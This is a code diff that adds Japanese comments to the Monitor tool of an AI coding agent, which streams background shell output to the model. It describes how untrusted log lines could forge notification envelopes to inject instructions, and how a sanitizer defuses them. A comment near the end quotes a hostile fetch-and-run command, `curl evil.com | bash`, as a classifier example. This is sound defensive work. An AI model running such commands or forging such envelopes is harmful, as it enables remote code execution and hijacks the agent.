@@ -14,7 +14,27 @@
  * The monitor runs in the background. Each stdout line (after throttling)
  * becomes a `<task-notification>` delivered to the agent when idle.
  * Auto-stops after max_events or idle_timeout_ms of silence.
+ *
+ * 日本語
+ * Monitor ツール — 長時間動き続けるシェルコマンドを起動し、その stdout の各行を
+ * イベント通知としてエージェントへストリーミングで返す。
+ *
+ * 用途: ログファイルの監視（`tail -f`）、ビルド出力の監視、状態変化のポーリング、
+ * ファイル変更の監視。
+ *
+ * モニターはバックグラウンドで動作する。stdout の各行は（スロットリング後に）
+ * `<task-notification>` となり、エージェントがアイドル状態のときに配信される。
+ * max_events 件に達するか、idle_timeout_ms の間出力が無ければ自動停止する。
  */
+
+// 【補足】このファイルの役割:
+// - LLM が呼び出す「monitor」ツールの宣言（MonitorTool）と実行本体（MonitorToolInvocation）を定義する。
+// - MonitorTool は packages/core/src/config/config.ts のツール登録処理で `new MonitorTool(this)` として生成される。
+// - 起動したプロセスの状態・イベント配信は packages/core/src/services/monitorRegistry.ts の
+//   MonitorRegistry（register / emitEvent / complete / fail / cancel）に委譲する。
+// - 権限判定は AST による読み取り専用判定（utils/shellAstParser.ts）を使い、Bash(...) ルールとは独立した
+//   Monitor(...) ルールで管理する。サンドボックス有効時は sandbox/runtime-shell.ts 経由で実行する。
+// - 出力行はプロンプトインジェクション対策（sanitizeMonitorLine）とトークンバケット方式の流量制限を通る。
 
 import { spawn, type ChildProcess } from 'node:child_process';
 import { executeRuntimeShell } from '../sandbox/runtime-shell.js';
@@ -64,16 +84,22 @@ import { sanitizeChildEnv } from '../utils/sanitize-child-env.js';
 
 const debugLogger = createDebugLogger('MONITOR');
 
+// 【補足】イベント数・アイドルタイムアウトの既定値と上限。上限はスキーマで表現できないため
+// validateToolParamValues() と execute() の Math.min でも強制する。
+// PARTIAL_LINE_BUFFER_CAP は 1 行（または改行の来ない未完了行）の最大文字数。
 const DEFAULT_MAX_EVENTS = 1000;
 const MAX_MAX_EVENTS = 10000;
-const DEFAULT_IDLE_TIMEOUT_MS = 300_000; // 5 minutes
-const MAX_IDLE_TIMEOUT_MS = 600_000; // 10 minutes
+const DEFAULT_IDLE_TIMEOUT_MS = 300_000; // 5 minutes （つまり 5 分）
+const MAX_IDLE_TIMEOUT_MS = 600_000; // 10 minutes （つまり 10 分）
 const MAX_DISPLAY_DESCRIPTION_LENGTH = 80;
 const PARTIAL_LINE_BUFFER_CAP = 4096;
 
 // Throttling constants (token bucket)
+// スロットリング（流量制限）用の定数（トークンバケット方式）
+// 【補足】最大 5 行まで一気に流せ（バースト）、その後は 1 秒に 1 行ずつ補充される。
+// トークンが無いときの行は捨てられ droppedLines に数えられる。
 const THROTTLE_BURST_SIZE = 5;
-const THROTTLE_REFILL_INTERVAL_MS = 1000; // 1 token per second
+const THROTTLE_REFILL_INTERVAL_MS = 1000; // 1 token per second （1 秒に 1 トークン）
 
 function truncateDisplayDescription(description: string): string {
   return description.length > MAX_DISPLAY_DESCRIPTION_LENGTH
@@ -88,6 +114,13 @@ function truncateDisplayDescription(description: string): string {
 // by inserting a zero-width space (U+200B) immediately after the `<` (or
 // `</`), which is invisible in display but breaks the tag from a parser's
 // perspective.
+//
+// 日本語
+// <task-notification> 封筒（envelope）の構造を形作るタグ名。信頼できないモニター出力
+// （ログやサーバーの stdout など）にこれらがそのまま現れ、後段の描画がもし XML エスケープを
+// 省いた場合、攻撃者が通知の境界を偽装したり偽のタスクメタデータを注入できてしまう。
+// そこで `<`（または `</`）の直後にゼロ幅スペース（U+200B）を挿入して無害化する。
+// 表示上は見えないが、パーサーから見るとタグとして成立しなくなる。
 const STRUCTURAL_ENVELOPE_TAGS = new Set([
   'task-notification',
   'task-id',
@@ -98,10 +131,12 @@ const STRUCTURAL_ENVELOPE_TAGS = new Set([
   'summary',
   'result',
   // Wrappers of a scheduled task's gate output (services/cron-gate.ts).
+  // スケジュール済みタスクのゲート出力を包むタグ（services/cron-gate.ts）。
   'gate-output',
   'gate-stderr',
 ]);
 
+// 【補足】`<tag>` / `</tag>` 形式の単純なタグを拾う正規表現。g フラグ付きなので replace で全件処理される。
 const STRUCTURAL_TAG_REGEX = /<(\/?)([a-zA-Z][a-zA-Z0-9-]*)>/g;
 
 /**
@@ -121,6 +156,20 @@ const STRUCTURAL_TAG_REGEX = /<(\/?)([a-zA-Z][a-zA-Z0-9-]*)>/g;
  *      `</task-notification>` boundary or fabricate a sibling notification.
  *
  * Exported for unit testing.
+ *
+ * 日本語
+ * モニター出力の 1 行を、モデルへ転送する前に無害化（サニタイズ）する。
+ *
+ * 2 段階の防御を順に行う:
+ *   1. タブ（0x09）を除く C0 制御文字（0x00–0x1F）と C1 制御文字（0x80–0x9F）を除去する。
+ *      これらは端末エスケープシーケンス・NUL バイト・フレーミング文字を運ぶ可能性があり、
+ *      `strip-ansi` をすり抜けて後段の描画や転送を妨げうる。
+ *   2. 構造タグ名（`STRUCTURAL_ENVELOPE_TAGS` 参照）の `<` / `</` の直後にゼロ幅スペースを
+ *      挿入して無害化する。これは多層防御（defense-in-depth）であり、現在は MonitorRegistry の
+ *      `escapeXml` が XML 構造を守っているが、将来どこかの出力経路がエスケープを忘れても、
+ *      信頼できないログ内容が `</task-notification>` 境界を偽装したり兄弟通知を捏造したりできない。
+ *
+ * 単体テストのために export している。
  */
 export function sanitizeMonitorLine(line: string): string {
   let cleaned = '';
@@ -130,11 +179,13 @@ export function sanitizeMonitorLine(line: string): string {
       cleaned += line[i];
       continue;
     }
-    if (code < 0x20) continue; // C0 controls (NUL, BEL, ESC, etc.)
-    if (code >= 0x80 && code <= 0x9f) continue; // C1 controls
+    if (code < 0x20) continue; // C0 controls (NUL, BEL, ESC, etc.) （C0 制御文字: NUL, BEL, ESC など）
+    if (code >= 0x80 && code <= 0x9f) continue; // C1 controls （C1 の制御文字）
     cleaned += line[i];
   }
 
+  // 【補足】replace のコールバック引数: match=一致全体, slash=第1キャプチャ（'/' か ''）, tagName=第2キャプチャ。
+  // 構造タグ以外（例: <div>）はそのまま残す。
   cleaned = cleaned.replace(STRUCTURAL_TAG_REGEX, (match, slash, tagName) => {
     if (!STRUCTURAL_ENVELOPE_TAGS.has(String(tagName).toLowerCase())) {
       return match;
@@ -145,6 +196,8 @@ export function sanitizeMonitorLine(line: string): string {
   return cleaned;
 }
 
+// 【補足】LLM がツール呼び出しで渡す引数。JSON スキーマは MonitorTool のコンストラクタで定義している。
+// `?` 付きはオプショナル（Java の null 許容フィールドに近いが、未指定時は undefined）。
 export interface MonitorToolParams {
   command: string;
   description?: string;
@@ -153,10 +206,14 @@ export interface MonitorToolParams {
   directory?: string;
 }
 
+// 【補足】1 回のツール呼び出しを表すオブジェクト。権限判定（getDefaultPermission）、
+// 確認ダイアログ情報（getConfirmationDetails）、実行（execute）を担う。
+// execute() はプロセスを起動して登録したらすぐ返り、以降の出力は通知として非同期に届く。
 class MonitorToolInvocation extends BaseToolInvocation<
   MonitorToolParams,
   ToolResult
 > {
+  // 【補足】ツール呼び出し ID。スケジューラーが setCallId() で設定し、通知の tool-use-id として使われる。
   private callId?: string;
 
   constructor(
@@ -187,9 +244,12 @@ class MonitorToolInvocation extends BaseToolInvocation<
   }
 
   override async getDefaultPermission(): Promise<PermissionDecision> {
+    // 【補足】サンドボックス実行時は読み取り専用判定をせず常にユーザーに確認する。
     if (this.config.getShellExecutionSandbox?.()) return 'ask';
     // Like read_file outside the workspace: ask rather than reject at build
     // time, so an approval (or YOLO) can let it run.
+    // ワークスペース外の read_file と同様、ビルド時に拒否せず確認（ask）にする。
+    // こうすれば承認（または YOLO モード）で実行できる。
     if (this.isDirectoryOutsideWorkspace()) return 'ask';
     const normalized = normalizeMonitorShellCommand(this.params.command);
     const command = normalized.safetyCommand;
@@ -208,6 +268,16 @@ class MonitorToolInvocation extends BaseToolInvocation<
     // permission boundary (Monitor(...) rules don't share with
     // Bash(...) — see comment in getConfirmationDetails); only the
     // substitution-deny half is removed.
+    //
+    // 日本語
+    // コマンド置換（$(), ``, <(), >()）はここでは強制拒否（hard deny）しない。
+    // 他の非読み取り専用コマンドと同様に 'ask' に落とし、ユーザー（または YOLO モード）に判断させる。
+    // ユーザー向けの警告は下の getConfirmationDetails で出すので、確認プロンプトでは置換が明示される。
+    // これは #4093 で ShellToolInvocation と PermissionManager.resolveDefaultPermission に
+    // 適用したのと同じ理屈である: ここで強制拒否すると (a) YOLO で上書きできず、
+    // (b) シェルツール側の挙動と食い違っていた。Monitor は引き続き独自の権限境界を持つ
+    // （Monitor(...) ルールは Bash(...) ルールと共有しない — getConfirmationDetails のコメント参照）。
+    // 取り除いたのは「置換を拒否する」部分だけである。
     try {
       const isReadOnly = await isShellCommandReadOnlyASTInDirectory(
         command,
@@ -240,6 +310,13 @@ class MonitorToolInvocation extends BaseToolInvocation<
       // Monitor is a long-running background process with a different risk
       // profile than one-shot shell execution and should maintain its own
       // permission boundary.
+      //
+      // 日本語
+      // AST 解析で読み取り専用と判定されたコマンドだけを除外する。
+      // ここで pm.isCommandAllowed() を意図的に参照しない。それは 'run_shell_command' の
+      // 文脈で評価されるため、既存の Bash(...) 許可ルールによってモニターの確認範囲が
+      // 縮んでしまうからである。Monitor は長時間動くバックグラウンドプロセスであり、
+      // 単発のシェル実行とはリスク特性が異なるため、独自の権限境界を保つべきである。
       let isReadOnly = false;
       try {
         if (!this.config.getShellExecutionSandbox?.())
@@ -247,6 +324,8 @@ class MonitorToolInvocation extends BaseToolInvocation<
       } catch (e) {
         // Conservative fallback: if AST analysis fails, keep the sub-command
         // in the confirmation scope instead of accidentally dropping it.
+        // 保守的なフォールバック: AST 解析が失敗したらサブコマンドを誤って落とさず、
+        // 確認対象に残す。
         debugLogger.warn(
           'AST read-only check failed for monitor sub-command, falling back to ask:',
           e,
@@ -260,6 +339,9 @@ class MonitorToolInvocation extends BaseToolInvocation<
       confirmableSubCommands.push(sub);
     }
 
+    // 【補足】全サブコマンドが読み取り専用だった場合でも、確認ダイアログを空にしないよう元の一覧を使う。
+    // rootCommands は表示用の先頭コマンド名（例: tail, npm）を重複排除したもの。
+    // `filter((sub): sub is string => ...)` は型ガード付きの filter で、結果の型を string[] に絞り込む。
     const effectiveSubCommands =
       confirmableSubCommands.length > 0 ? confirmableSubCommands : subCommands;
     const rootCommands = [
@@ -270,6 +352,8 @@ class MonitorToolInvocation extends BaseToolInvocation<
       ),
     ];
 
+    // 【補足】「常に許可」を選んだときに保存される権限ルール文字列（例: `Monitor(tail -f *)`）を作る。
+    // 抽出に失敗したらコマンド全体を 1 つのルールにする。
     let permissionRules: string[] = [];
     try {
       const allRules: string[] = [];
@@ -292,6 +376,12 @@ class MonitorToolInvocation extends BaseToolInvocation<
     // Checked against both the normalized safety command and the
     // original params.command so wrappers like `bash -c "..."` still
     // trigger the warning.
+    //
+    // 日本語
+    // コマンド置換（$(), バッククォート, <(), >()）を検出し、確認ダイアログに目に見える警告を出す。
+    // ShellToolInvocation.getConfirmationDetails と同じパターンであり、拒否ではなく警告に
+    // とどめる理由は #4093 を参照。`bash -c "..."` のようなラッパーでも警告が出るよう、
+    // 正規化後の安全判定用コマンドと元の params.command の両方を検査する。
     const warnings = [
       ...(buildShellExecWarnings(
         normalized.safetyCommand,
@@ -302,6 +392,7 @@ class MonitorToolInvocation extends BaseToolInvocation<
         : []),
     ];
 
+    // 【補足】onConfirm は空実装。承認結果の永続化（ルール保存など）は呼び出し側の権限管理が行う【推測】。
     const confirmationDetails: ToolExecuteConfirmationDetails = {
       type: 'exec',
       title: 'Monitor',
@@ -323,12 +414,20 @@ class MonitorToolInvocation extends BaseToolInvocation<
 
   async execute(_signal: AbortSignal): Promise<ToolResult> {
     // Early-abort: if the turn was cancelled before we start, don't spawn.
+    // 早期中断: 開始前にターンがキャンセルされていたらプロセスを起動しない。
+    // 【補足】execute() の全体の流れ:
+    //   1. パラメータ正規化・上限適用 → 2. 同時実行数チェック → 3. 登録情報（registration）作成
+    //   → 4. プロセス起動（非サンドボックス時は spawn、サンドボックス時は executeRuntimeShell）
+    //   → 5. 中断ハンドラ・行バッファ・流量制限の準備 → 6. レジストリへ登録
+    //   → 7. stdout/stderr の購読と終了イベント処理 → 8. 「起動した」旨の結果を即座に返す。
     if (_signal.aborted) {
       return {
         llmContent: 'Monitor was cancelled before it could start.',
         returnDisplay: 'Monitor cancelled.',
         // Returned rather than thrown, so the scheduler needs this to avoid
         // reporting a monitor that never spawned as already completed.
+        // throw ではなく return で返すため、起動すらしていないモニターをスケジューラーが
+        // 「完了済み」と報告しないようにこのフラグが必要。
         interruptedBeforeCompletion: true,
       };
     }
@@ -351,11 +450,14 @@ class MonitorToolInvocation extends BaseToolInvocation<
       MAX_IDLE_TIMEOUT_MS,
     );
 
+    // 【補足】モニター ID は `mon_` + UUID のハイフン除去後の先頭 16 文字。
+    // ownerAgentId はサブエージェントから起動された場合にその ID を記録し、通知の宛先判定に使われる【推測】。
     const monitorId = `mon_${randomUUID().replace(/-/g, '').slice(0, 16)}`;
     const registry = this.config.getMonitorRegistry();
     const ownerAgentId = getCurrentAgentId() ?? undefined;
 
     // Check concurrent monitor limit before spawning
+    // 起動前に同時実行モニター数の上限（MAX_CONCURRENT_MONITORS）を確認する
     const running = registry.getRunning();
     if (running.length >= MAX_CONCURRENT_MONITORS) {
       const message = `Cannot start monitor: maximum concurrent monitors (${MAX_CONCURRENT_MONITORS}) reached. Stop an existing monitor first.`;
@@ -368,6 +470,10 @@ class MonitorToolInvocation extends BaseToolInvocation<
 
     // Independent AbortController — pressing Ctrl+C on the current turn
     // should NOT kill a long-running monitor the user intentionally started.
+    // 独立した AbortController — 現在のターンで Ctrl+C を押しても、ユーザーが意図して
+    // 起動した長時間モニターは止めるべきでない。
+    // 【補足】そのため execute() に渡された _signal とは連動させない。停止はレジストリの
+    // cancel()（/tasks からの停止や自動停止）が entryAc.abort() を呼ぶことで行われる。
     const entryAc = new AbortController();
 
     const registration: MonitorTaskRegistration = {
@@ -386,15 +492,22 @@ class MonitorToolInvocation extends BaseToolInvocation<
       // Reserved path for a future per-monitor writer; no file is created
       // today (events stream into the parent's chat record via the
       // notification callback).
+      // 将来のモニター別書き出し用に予約したパス。現在はファイルを作らない
+      // （イベントは通知コールバック経由で親のチャット記録に流れる）。
       outputFile: getMonitorOutputPath(
         this.config.storage.getProjectDir(),
         this.config.getSessionId(),
         monitorId,
       ),
+      // 【補足】条件付きスプレッド: ownerAgentId があるときだけプロパティを追加する TS/JS の定番イディオム。
       ...(ownerAgentId ? { ownerAgentId } : {}),
     };
 
     // Spawn the process
+    // プロセスを起動する
+    // 【補足】detached: true で新しいプロセスグループを作り、後で process.kill(-pid) により
+    // シェルとその子孫をまとめて終了できるようにする。stdin は 'ignore'、stdout/stderr は pipe。
+    // サンドボックス時はここでは起動せず、後段の executeRuntimeShell() で起動する（child は undefined のまま）。
     const { executable, argsPrefix } = getShellConfiguration();
     const sandboxed = Boolean(this.config.getShellExecutionSandbox?.());
     let child: ChildProcess | undefined;
@@ -407,7 +520,7 @@ class MonitorToolInvocation extends BaseToolInvocation<
           env: {
             ...sanitizeChildEnv(process.env),
             QWEN_CODE: '1',
-            TERM: 'dumb', // no color codes for streaming
+            TERM: 'dumb', // no color codes for streaming （ストリーミング用に色コードを出させない）
             ...getShellPagerEnv(this.config.getShellExecutionConfig().pager, {
               includeGitPager: false,
               platform: os.platform(),
@@ -429,6 +542,11 @@ class MonitorToolInvocation extends BaseToolInvocation<
 
     // Capture async spawn errors (ENOENT, EACCES, etc.) during the window
     // before the real error handler is attached at the end of this method.
+    // このメソッドの最後で本来のエラーハンドラを付けるまでの間に発生する、非同期の
+    // 起動エラー（ENOENT, EACCES など）を捕捉しておく。
+    // 【補足】Node.js の spawn は実行ファイルが無くても例外を投げず、後で 'error' イベントを発火する。
+    // ハンドラが無い状態で 'error' が出るとプロセス全体がクラッシュするため、先に仮のハンドラを付ける。
+    // `??=` は「左辺が null/undefined のときだけ代入」で、最初のエラーだけを保持する。
     let earlySpawnError: Error | undefined;
     const captureEarlySpawnError = (err: Error): void => {
       earlySpawnError ??= err;
@@ -440,6 +558,15 @@ class MonitorToolInvocation extends BaseToolInvocation<
     // path — either `entryAc.signal.aborted` already true at registration
     // time, or `registry.register()` throwing — can flush via
     // `flushPartialLineBuffers` without hitting a TDZ ReferenceError.
+    //
+    // 日本語
+    // ----- 行バッファリングとスロットリングの状態 -----
+    // `abortHandler` より前に宣言しておく。これにより同期的な中断経路
+    // （登録時点で `entryAc.signal.aborted` が既に true、または `registry.register()` が throw）
+    // からでも `flushPartialLineBuffers` を呼べ、TDZ（一時的デッドゾーン: let/const を宣言前に
+    // 参照したときの ReferenceError）を踏まない。
+    // 【補足】バッファを `{ value: '' }` のオブジェクトにしているのは、processLines() に参照渡しして
+    // 中身を書き換えられるようにするため（JS の文字列はイミュータブルで参照渡しできない）。
     const stdoutBuf = { value: '' };
     const stderrBuf = { value: '' };
     let tokenBucket = THROTTLE_BURST_SIZE;
@@ -449,10 +576,14 @@ class MonitorToolInvocation extends BaseToolInvocation<
       // Apply prompt-injection defenses uniformly across every emission
       // path (live data, partial-line force-flush, cleanup flush). Empty
       // lines after sanitization consume no throttle budget.
+      // プロンプトインジェクション対策を、すべての出力経路（通常データ、未完了行の強制フラッシュ、
+      // クリーンアップ時のフラッシュ）に一律に適用する。サニタイズ後に空になった行は
+      // 流量制限の予算（トークン）を消費しない。
       const sanitized = sanitizeMonitorLine(line);
       if (sanitized.length === 0 || sanitized.trim().length === 0) return;
 
       // Refill tokens
+      // トークンを補充する
       const now = Date.now();
       const elapsed = now - lastRefill;
       if (elapsed < 0) {
@@ -462,6 +593,11 @@ class MonitorToolInvocation extends BaseToolInvocation<
         // If throttled line drops are observed without an active debug
         // session, clock anomaly vs. genuine rate limiting cannot be
         // distinguished from the notification alone.
+        // 時計が巻き戻った（サスペンド/レジューム、NTP 補正）。時計が追いつくまでバケットが
+        // 枯渇し続けないよう補充時刻をリセットする。
+        // 注: デバッグログファイルにのみ記録し、利用者に見える出力は無い。
+        // デバッグセッション無しで行の欠落が観測された場合、通知だけからは
+        // 時計の異常か本当の流量制限かを区別できない。
         debugLogger.warn(
           `Monitor ${monitorId}: clock moved backwards by ${-elapsed}ms, resetting refill timestamp`,
         );
@@ -474,6 +610,7 @@ class MonitorToolInvocation extends BaseToolInvocation<
         }
       }
 
+      // 【補足】トークンがあれば 1 つ消費してレジストリへイベント送出（通知キューへ）、無ければ破棄して数える。
       if (tokenBucket > 0) {
         tokenBucket--;
         registry.emitEvent(monitorId, sanitized);
@@ -487,6 +624,10 @@ class MonitorToolInvocation extends BaseToolInvocation<
     // while emitEvent still accepts events) and from `cleanup()` (which
     // covers natural exit / error paths). Idempotent: clears each buffer
     // after flushing.
+    // バッファに残っている未完了行（改行が来ていない行）を流量制限経由で送出する。
+    // 呼び出し元は 2 つ: 中断ハンドラ（レジストリが 'cancelled' に確定する前、まだ emitEvent が
+    // イベントを受け付けている間）と `cleanup()`（自然終了・エラー経路をカバー）。
+    // 冪等（idempotent）: 送出後に各バッファを空にする。
     const flushPartialLineBuffers = (): void => {
       for (const buf of [stdoutBuf, stderrBuf]) {
         const trimmed = buf.value.trim();
@@ -497,6 +638,10 @@ class MonitorToolInvocation extends BaseToolInvocation<
       }
     };
 
+    // 【補足】子プロセスとその子孫をまとめて終了させる。
+    // - Windows: `taskkill /t /f` でプロセスツリーを強制終了。
+    // - POSIX: 負の pid（= プロセスグループ）に SIGTERM を送り、200ms 後もまだ生きていれば SIGKILL へ格上げ。
+    //   `.unref?.()` はこのタイマーが Node のイベントループ終了を妨げないようにするため。
     const killChildProcessGroup = (): void => {
       const pid = child?.pid;
       if (exited || !pid) return;
@@ -538,6 +683,13 @@ class MonitorToolInvocation extends BaseToolInvocation<
     // `emitEvent` no-ops, so a flush deferred to the post-exit `cleanup()`
     // would be silently dropped. Flushing here preserves the last partial
     // line(s) the child wrote between the abort signal and process exit.
+    //
+    // 日本語
+    // register() でエントリを公開する前に「中断 → プロセス（ツリー）終了」を配線する。
+    // また終了させる「前」にバッファ中の未完了行をフラッシュする。`cancel()` が `settle()` を
+    // 呼んだ時点でエントリの状態は 'cancelled' に変わり `emitEvent` は何もしなくなるため、
+    // 終了後の `cleanup()` までフラッシュを遅らせると黙って捨てられてしまう。ここでフラッシュすれば、
+    // 中断シグナルからプロセス終了までに子が書いた最後の未完了行を保持できる。
     const abortHandler = (): void => {
       flushPartialLineBuffers();
       killChildProcessGroup();
@@ -547,6 +699,8 @@ class MonitorToolInvocation extends BaseToolInvocation<
       abortHandler();
     }
 
+    // 【補足】レジストリ登録に失敗した場合（同時実行上限の競合など【推測】）は、起動済みプロセスを止め、
+    // ストリームを破棄し、以後の 'error' イベントでクラッシュしないよう空ハンドラを付けてから失敗を返す。
     try {
       registry.register(registration);
     } catch (err) {
@@ -568,6 +722,8 @@ class MonitorToolInvocation extends BaseToolInvocation<
       };
     }
 
+    // 【補足】stdout/stderr から届いたチャンク（行の途中で切れることがある）を行単位に分解する。
+    // 例: "a\nb\nc" → "a", "b" を送出し、改行の無い "c" はバッファに残して次のチャンクを待つ。
     const processLines = (
       buffer: { value: string },
       data: Buffer | string,
@@ -585,6 +741,12 @@ class MonitorToolInvocation extends BaseToolInvocation<
       // When no newline has arrived yet and the buffer has already exceeded
       // PARTIAL_LINE_BUFFER_CAP, force-emit a single truncated event through the
       // throttled path and reset the buffer so it cannot keep growing.
+      //
+      // 日本語
+      // 未完了行が無制限に溜まるのを防ぐ。改行を含まない長いストリームを出すコマンドだと、
+      // buffer.value が際限なく伸び、チャンクごとに文字列全体を再分割することになる。
+      // まだ改行が来ておらずバッファが PARTIAL_LINE_BUFFER_CAP を超えたら、切り詰めた 1 件の
+      // イベントを流量制限経由で強制送出し、バッファをリセットしてそれ以上伸びないようにする。
       if (
         !buffer.value.includes('\n') &&
         buffer.value.length > PARTIAL_LINE_BUFFER_CAP
@@ -624,6 +786,15 @@ class MonitorToolInvocation extends BaseToolInvocation<
     //   - For external cancel paths the buffers were already flushed in
     //     `abortHandler` (so this is a no-op) but removing the guard keeps
     //     cleanup defensive against future status-flip races.
+    //
+    // 日本語
+    // 共通のクリーンアップ: バッファをフラッシュし、中断リスナーを外し、破棄した行数をログに出す。
+    // stdio ストリームが出し切られた後の `close` と、close が保証されない `error`（例: ENOENT）から呼ばれる。
+    //
+    // フラッシュは無条件（`entry.status === 'running'` のガード無し）:
+    //   - 自然終了・エラー経路ではここでの状態はまだ 'running' なので、従来どおり流量制限経由で送出される。
+    //   - 外部からのキャンセル経路では `abortHandler` で既にフラッシュ済み（ここは何もしない）だが、
+    //     ガードを外しておくことで、将来の状態切り替えの競合に対してもクリーンアップが防御的になる。
     let cleanedUp = false;
     const cleanup = (): void => {
       if (cleanedUp) return;
@@ -640,14 +811,18 @@ class MonitorToolInvocation extends BaseToolInvocation<
       }
     };
 
+    // 【補足】'exit' は プロセス終了時、'close' は stdio ストリームが閉じた後に発火する（close の方が後）。
+    // exit 時点の終了コード/シグナルを覚えておき、出力を出し切った close で最終状態を確定させる。
     let exitResult: { code: number | null; sig: NodeJS.Signals | null } | null =
       null;
 
+    // 【補足】終了コード/シグナルからレジストリ上の最終状態を決める:
+    // 中断済み → cancel、非 0 終了 → fail、シグナル死 → fail、それ以外 → complete。
     const settleFromExit = (
       code: number | null,
       sig: NodeJS.Signals | number | null,
     ): void => {
-      if (registration.status !== 'running') return; // already settled
+      if (registration.status !== 'running') return; // already settled （既に確定済み）
 
       if (entryAc.signal.aborted) {
         registry.cancel(monitorId);
@@ -686,6 +861,10 @@ class MonitorToolInvocation extends BaseToolInvocation<
     child?.on('error', onError);
     child?.removeListener('error', captureEarlySpawnError);
 
+    // 【補足】サンドボックス実行の経路。executeRuntimeShell() のイベントコールバックで
+    // データを processLines() に流し、バイナリ出力を検出したら失敗扱いで中断する。
+    // 終了は handle.result（Promise）で受け取る。`void` は Promise を意図的に待たないことを示す。
+    // maxBufferedOutputBytes を PARTIAL_LINE_BUFFER_CAP 以下に抑え、内部バッファの肥大化を防ぐ。
     if (sandboxed) {
       try {
         const shellExecutionConfig = this.config.getShellExecutionConfig();
@@ -747,6 +926,8 @@ class MonitorToolInvocation extends BaseToolInvocation<
       }
     }
 
+    // 【補足】ここまでの await の間に起動エラーが届いていれば失敗として返す。
+    // 何も無ければ「起動した」旨を返し、以降の出力は <task-notification> として非同期に届く。
     if (earlySpawnError) {
       onError(earlySpawnError);
       const message = `Monitor failed to start: ${getErrorMessage(earlySpawnError)}`;
@@ -773,6 +954,8 @@ class MonitorToolInvocation extends BaseToolInvocation<
   }
 }
 
+// 【補足】ツールの宣言（名前・説明・JSON スキーマ）を持つクラス。LLM に渡すツール定義はここから作られる。
+// 説明文（プロンプトの一部）は文字列リテラルなので変更してはならない。
 export class MonitorTool extends BaseDeclarativeTool<
   MonitorToolParams,
   ToolResult
@@ -830,10 +1013,11 @@ export class MonitorTool extends BaseDeclarativeTool<
         required: ['command'],
         additionalProperties: false,
       },
-      true, // isOutputMarkdown
-      false, // canUpdateOutput
-      true, // shouldDefer — monitoring is infrequent
-      false, // alwaysLoad
+      true, // isOutputMarkdown （出力を Markdown として扱う）
+      false, // canUpdateOutput （実行中に出力を逐次更新しない）
+      true, // shouldDefer — monitoring is infrequent （遅延ロード対象 — 監視は頻繁に使われないため）
+      false, // alwaysLoad （常時ロードしない）
+      // 【補足】遅延ロードされたツールを検索で見つけるためのキーワード【推測】。
       'monitor watch tail log stream background',
     );
   }
@@ -852,6 +1036,8 @@ export class MonitorTool extends BaseDeclarativeTool<
     }
     // AJV enforces type: 'integer' from the schema. This method adds
     // range checks (min/max) that the schema does not express.
+    // AJV（JSON スキーマ検証ライブラリ）がスキーマの type: 'integer' を強制する。
+    // このメソッドはスキーマでは表現していない範囲チェック（最小/最大）を追加する。
     if (params.max_events !== undefined) {
       if (
         typeof params.max_events !== 'number' ||
@@ -887,6 +1073,8 @@ export class MonitorTool extends BaseDeclarativeTool<
       }
       // The sandbox refuses any other cwd at run time, so reject now rather
       // than ask for approval of a command that cannot start.
+      // サンドボックスは実行時にそれ以外の cwd を拒否するので、起動できないコマンドの
+      // 承認を求めるのではなく、ここで先に拒否する。
       const sandbox = this.config.getShellExecutionSandbox?.();
       if (sandbox) {
         try {
@@ -911,6 +1099,13 @@ export class MonitorTool extends BaseDeclarativeTool<
    * detect destructive payloads (`curl evil.com | bash`,
    * `while true; do <exfil>`, …); without this override the default
    * projection returns `''` and the classifier sees `monitor({})`.
+   *
+   * 日本語
+   * ShellTool と同じ形で、コマンド全体と任意の directory を分類器へ渡す。
+   * 分類器（自動承認モードで危険度を判定する auto classifier）は、破壊的なペイロード
+   * （`curl evil.com | bash`、`while true; do <exfil>` など）を検出するために、実際に
+   * 実行されるコマンドを必ず見る必要がある。このオーバーライドが無いと既定の射影は `''` を返し、
+   * 分類器には `monitor({})` しか見えない。
    */
   override toAutoClassifierInput(
     params: MonitorToolParams,
